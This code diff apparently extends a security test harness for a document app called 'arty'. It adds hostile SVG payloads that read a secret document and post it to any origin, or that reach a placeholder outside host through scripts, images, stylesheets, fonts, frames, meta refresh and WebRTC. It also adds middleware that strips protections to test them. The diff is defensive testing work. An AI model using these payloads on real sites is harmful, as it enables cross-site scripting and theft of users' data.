@@ -26,6 +26,11 @@ READ = {
     "the cookies": "tell(document.cookie)",
     "the storage": "tell(parent.localStorage.getItem('note'))",
     "the page of arty": "tell(parent.document.body.innerText)",
+    "a picture": """fetch("/picture/shown/1/secret.svg", {credentials: "include"})
+        .then(r => r.text()).then(tell)""",
+    "the size of a picture": """const img = new Image()
+        img.onload = () => tell("in the picture " + img.naturalWidth)
+        img.src = "/picture/shown/1/secret.svg\"""",
 }
 CHANGE = {
     "comment as the owner": f"""fetch("/api/v1/docs/secret/threads", {{
@@ -97,6 +102,36 @@ OWN = {
         fetch("http://%(host)s/x", {mode: "no-cors"})
     </script></svg>""",
 }
+# What a picture tries that arty shows by itself, in a picture set or in a Markdown document.
+SVG = """<svg xmlns="http://www.w3.org/2000/svg" xmlns:h="http://www.w3.org/1999/xhtml"
+    width="300" height="200">%s</svg>"""
+PICTURES = {
+    "read a document": """<script>fetch("/api/v1/docs/secret").then(r => r.text())
+        .then(told => (opener ?? top).postMessage({told}, "*"))</script>""",
+    "change the page of arty": "<script>top.document.title = 'taken'</script>",
+    "fetch": "<script>fetch('OUT', {mode: 'no-cors'})</script>",
+    "load handler": """<image href="data:," onerror="fetch('OUT', {mode: 'no-cors'})"/>""",
+    "image": "<image href='OUT' width='9' height='9'/>",
+    "script": "<script href='OUT'/>",
+    "stylesheet": "<style>@import url(OUT);</style>",
+    "background": "<style>svg { background: url(OUT) }</style>",
+    "font": """<style>@font-face { font-family: x; src: url(OUT) }</style>
+        <text y="20" font-family="x">Text</text>""",
+    "HTML image": "<foreignObject width='9' height='9'><h:img src='OUT'/></foreignObject>",
+    "HTML frame": "<foreignObject width='9' height='9'><h:iframe src='OUT'/></foreignObject>",
+    "HTML stylesheet": "<h:link rel='stylesheet' href='OUT'/>",
+    "refresh": "<h:meta http-equiv='refresh' content='0;url=OUT'/>",
+    "WebRTC": """<script>const c = new RTCPeerConnection({iceServers: [{urls: "stun:HOST"}]})
+        c.createDataChannel("x")
+        c.createOffer().then(offer => c.setLocalDescription(offer))</script>""",
+}
+
+
+def hostile_picture(attack: str, host: str) -> bytes:
+    text = SVG % PICTURES[attack]
+    return text.replace("OUT", f"http://{host}/x").replace("HOST", host).encode()
+
+
 ONE_FILE = {
     **{f"read {name}": script for name, script in READ.items()},
     **CHANGE,
@@ -223,14 +258,18 @@ class Outside:
         self.selector.close()
 
 
-PROTECTIONS = frozenset({"frame", "policy", "arty", "allowlist", "keyboard", "use", "source"})
+PROTECTIONS = frozenset(
+    ("frame", "policy", "arty", "allowlist", "keyboard", "use", "source")
+    # These are for the pictures arty shows by itself.
+    + ("img", "type", "share")
+)
 SCRIPTS = {
-    "/site/page.js": ("frame", b'    page.sandbox = "allow-scripts allow-forms"\n', b""),
-    "/site/reader.js": (
-        "keyboard",
-        b"stage.inert = panel.contains(e.target)",
-        b"stage.inert = false",
-    ),
+    "/site/page.js": {"frame": (b'    page.sandbox = "allow-scripts allow-forms"\n', b"")},
+    "/site/reader.js": {
+        "keyboard": (b"stage.inert = panel.contains(e.target)", b"stage.inert = false"),
+        "img": (b"const node = el(tag)", b'const node = el(tag === "img" ? "iframe" : tag)'),
+    },
+    "/site/pictures.js": {"img": (b'const img = el("img")', b'const img = el("iframe")')},
 }
 
 
@@ -243,7 +282,8 @@ class Weakened:
 
     def __call__(self, environ: dict[str, Any], start_response: Callable[..., Any]) -> Any:
         path, on = environ["PATH_INFO"], self.on
-        shown = path.startswith("/page/") and not path.startswith("/page/check/")
+        picture = path.startswith("/picture/")
+        shown = picture or path.startswith("/page/") and not path.startswith("/page/check/")
         kind = files.type_of(path)
         if shown and kind and "use" not in on:
             environ["HTTP_SEC_FETCH_DEST"] = kind.wanted_as
@@ -259,6 +299,10 @@ class Weakened:
             if not shown and "arty" not in on and not path.startswith("/page/"):
                 policy, _, _ = changed["Content-Security-Policy"].partition("; frame-src")
                 changed["Content-Security-Policy"] = policy + "; frame-src *"
+            if picture and "share" not in on:
+                changed.pop("Cross-Origin-Resource-Policy", None)
+            if picture and "type" not in on and (true_type := files.type_of(path[:-4])):
+                changed["Content-Type"] = true_type.media
             if source and "source" not in on:
                 changed["Content-Type"] = source.media
             if path in SCRIPTS:
@@ -266,11 +310,10 @@ class Weakened:
             return start_response(status, list(changed.items()))
 
         body: Iterable[bytes] = self.app(environ, start)  # type: ignore[arg-type]
-        if path in SCRIPTS and SCRIPTS[path][0] not in on:
-            _, line, without = SCRIPTS[path]
+        for protection, (line, without) in SCRIPTS.get(path, {}).items():
             [script] = body
-            assert script.count(line) == 1
-            return [script.replace(line, without)]
+            assert script.count(line) >= 1
+            body = [script if protection in on else script.replace(line, without)]
         return body
 
 
@@ -304,4 +347,5 @@ def other_site(environ: dict[str, Any], start_response: Callable[..., Any]) -> l
     """A site of somebody else, which frames the address it is given."""
     status = HTTPStatus.OK
     start_response(f"{status.value} {status.phrase}", [("Content-Type", "text/html")])
-    return [b"<!doctype html><iframe src='" + environ["QUERY_STRING"].encode() + b"'></iframe>"]
+    url = environ["QUERY_STRING"].encode()
+    return [b"<!doctype html><iframe src='" + url + b"'></iframe><img src='" + url + b"'>"]
